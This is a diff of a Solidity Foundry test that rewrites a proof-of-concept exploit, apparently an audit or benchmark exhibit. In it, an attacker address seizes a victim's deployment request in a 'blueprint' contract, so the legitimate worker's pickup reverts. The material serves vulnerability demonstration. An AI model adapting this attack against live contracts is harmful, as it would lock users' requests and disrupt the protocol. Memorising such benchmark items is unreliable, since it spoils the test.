@@ -1,64 +1,65 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
-contract Exploit_509_L02_r1 is ExhibitHarness {
-    bytes32 constant PROJ_A = keccak256("projA");
-    bytes32 constant PROJ_B = keccak256("projB");
-    string constant PROPOSAL = "base64ProposalData";
-    string constant SERVER = "https://server.example";
-    uint256 constant OWNER_PK = 0xA11CE;
-    bytes4 constant SUBMIT_SEL = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
+contract Exploit_509_L05_r1 is ExhibitHarness {
+    address constant ATTACKER = address(0xBAD);
+    address constant LEGIT_WORKER = address(0xC0FFEE);
+    address constant VICTIM = address(0xBEEF);
+    address constant OTHER_USER = address(0xB0B);
+
+    bytes32 projectA;
+    bytes32 projectB;
+    bytes32 reqA;
+    bytes32 reqB;
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-
-        address owner = vm.addr(OWNER_PK);
-        address relayer = address(0xCAFE);
-        address goodWorker = address(0x600D);
-        address badWorker = address(0xBAD);
-
-        _victim(owner);
-        _victim(goodWorker);
-        _attacker(badWorker);
+        _attacker(ATTACKER);
+        _victim(VICTIM);
         _protocol(address(blueprint));
 
-        // Setup: owner creates project A + open deployment request
-        bytes32 reqA = _createOpenRequest(owner, PROJ_A);
+        _setup();
+        _createRequests();
 
-        // Probe before: legitimate worker picks up request A
-        bytes memory dataBefore = abi.encodeWithSelector(SUBMIT_SEL, PROJ_A, reqA);
-        vm.prank(goodWorker);
-        bool okBefore = _probe("workerPickup", address(blueprint), dataBefore);
-        assertTrue(okBefore, "before probe failed");
+        vm.prank(LEGIT_WORKER);
+        bool okBefore = _probe(
+            "workerPickup",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectA, reqA)
+        );
+        assertTrue(okBefore, "legit pickup before attack failed");
 
-        // Attack: relayer submits owner-signed request for project B; bad worker grabs it
-        bytes32 reqB = _submitSignedRequest(relayer, PROJ_B);
-        vm.prank(badWorker);
-        bool accepted = blueprint.submitDeploymentRequest(PROJ_B, reqB);
-        assertTrue(accepted, "bad worker pickup failed");
+        vm.prank(ATTACKER);
+        blueprint.submitDeploymentRequest(projectB, reqB);
 
-        // Probe after: intended worker tries to pick up fresh request B -> reverts
-        bytes memory dataAfter = abi.encodeWithSelector(SUBMIT_SEL, PROJ_B, reqB);
-        vm.prank(goodWorker);
-        bool okAfter = _probe("workerPickup", address(blueprint), dataAfter);
-        assertFalse(okAfter, "after probe should revert");
-
-        // Confirm request B is stuck in Pickup with the malicious worker
-        (, address worker) = blueprint.requestDeploymentStatus(reqB);
-        assertEq(worker, badWorker, "worker not badWorker");
+        vm.prank(LEGIT_WORKER);
+        bool okAfter = _probe(
+            "workerPickup",
+            address(blueprint),
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", projectB, reqB)
+        );
+        assertFalse(okAfter, "legit pickup after attack should revert");
     }
 
-    function _createOpenRequest(address owner, bytes32 projectId) private returns (bytes32) {
-        vm.prank(owner);
-        return blueprint.createProjectIDAndDeploymentRequest(projectId, PROPOSAL, SERVER);
+    function _setup() private {
+        MockERC721 nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(VICTIM);
+        nft.mint(VICTIM, 1);
     }
 
-    function _submitSignedRequest(address relayer, bytes32 projectId) private returns (bytes32) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, PROPOSAL, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(OWNER_PK, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-        vm.prank(relayer);
-        return blueprint.createProjectIDAndDeploymentRequestWithSig(projectId, PROPOSAL, SERVER, sig);
+    function _createRequests() private {
+        projectA = bytes32(uint256(0xA1));
+        projectB = bytes32(uint256(0xB1));
+        string memory prop = "proposal";
+        string memory url = "https://example.com";
+
+        vm.prank(OTHER_USER);
+        reqA = blueprint.createProjectIDAndDeploymentRequest(projectA, prop, url);
+
+        vm.prank(VICTIM);
+        reqB = blueprint.createAgentWithWhitelistUsers(projectB, prop, dummyAddress, url, 1);
     }
 }
